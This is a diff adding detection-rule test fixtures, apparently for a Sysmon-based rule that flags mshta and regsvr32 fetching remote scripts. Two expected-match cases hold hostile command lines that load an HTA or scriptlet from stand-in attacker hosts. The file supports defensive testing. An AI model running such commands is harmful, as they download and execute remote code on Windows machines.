@@ -1,0 +1,4 @@
+{"name": "tp_mshta_remote_hta", "expected_match": true, "event": {"decoder": "sysmon", "win": {"eventdata": {"image": "C:\\Windows\\System32\\mshta.exe"}}, "full_log": "mshta.exe http://198.51.100.42/evil.hta"}}
+{"name": "tp_regsvr32_squiblydoo", "expected_match": true, "event": {"decoder": "sysmon", "win": {"eventdata": {"image": "C:\\Windows\\System32\\regsvr32.exe"}}, "full_log": "regsvr32.exe /s /n /u /i:https://evil.test/file.sct scrobj.dll"}}
+{"name": "fp_regsvr32_local_dll", "expected_match": false, "event": {"decoder": "sysmon", "win": {"eventdata": {"image": "C:\\Windows\\System32\\regsvr32.exe"}}, "full_log": "regsvr32.exe /s C:\\Program Files\\Common\\legit.dll"}}
+{"name": "fp_chrome_https_url", "expected_match": false, "event": {"decoder": "sysmon", "win": {"eventdata": {"image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}}, "full_log": "chrome.exe https://docs.microsoft.com"}}
